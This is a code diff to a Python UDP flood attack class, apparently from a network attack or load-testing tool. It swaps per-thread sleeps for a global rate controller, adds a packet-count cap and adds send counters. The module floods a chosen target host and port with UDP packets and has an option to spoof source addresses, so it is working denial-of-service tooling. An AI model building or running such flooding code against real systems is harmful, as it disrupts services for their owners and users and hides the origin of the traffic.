@@ -1,10 +1,10 @@
 import asyncio
-import random
 from typing import Any
 
 import structlog
 
 from attack.base import BaseAttacker
+from core.rate_controller import GlobalRateController
 from utils.packet import PacketCrafter
 
 logger = structlog.get_logger(__name__)
@@ -22,6 +22,7 @@ class UDPFloodAttack(BaseAttacker):
         packet_size: int = 512,
         threads: int = 10,
         spoof: bool = False,
+        max_packets: int = 0,
         **kwargs: Any,
     ) -> None:
         if not PacketCrafter.PACKET_AVAILABLE:
@@ -29,21 +30,28 @@ class UDPFloodAttack(BaseAttacker):
             self.session.fail("scapy not available")
             return
 
-        per_thread_rate = max(1, rate // threads)
-        interval = 1.0 / per_thread_rate if per_thread_rate > 0 else 0.001
+        controller = GlobalRateController(rate)
 
         async def worker() -> None:
             while not self.session.is_stopped:
                 await self.session._pause_event.wait()
+                await controller.acquire()
+                if max_packets and self.session.stats.requests_attempted >= max_packets:
+                    self.session.stop()
+                    return
+                self.session.stats.requests_attempted += 1
                 sent = PacketCrafter.send_udp_flood(target, port, count=1, payload_size=packet_size, spoof=spoof)
                 if sent:
                     self.session.stats.packets_sent += 1
+                    self.session.stats.packets_local_sent += 1
                     self.session.stats.bytes_sent += packet_size
                 else:
                     self.session.stats.errors += 1
-                await asyncio.sleep(interval)
+                if max_packets and self.session.stats.requests_attempted >= max_packets:
+                    self.session.stop()
 
         tasks = [asyncio.create_task(worker()) for _ in range(threads)]
+        self.session._rate_samples = controller.samples
 
         try:
             await self.session.wait_for_stop()
